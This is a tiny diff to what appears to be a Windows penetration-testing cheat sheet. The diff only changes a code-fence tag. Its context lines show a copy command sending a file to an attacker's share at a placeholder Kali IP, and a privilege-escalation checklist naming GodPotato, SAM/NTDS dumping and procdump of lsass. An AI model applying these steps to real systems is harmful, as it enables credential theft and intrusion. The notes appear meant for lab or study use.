@@ -393,7 +393,7 @@ copy C:\Temp\file.txt \\<KALI_IP>\share\
 
 ## Checklist de PrivEsc Windows
 
-```
+```text
 [ ] whoami /priv → SeImpersonate → GodPotato
 [ ] whoami /priv → SeBackupPrivilege → dump SAM/NTDS
 [ ] whoami /priv → SeDebugPrivilege → procdump lsass / migrate
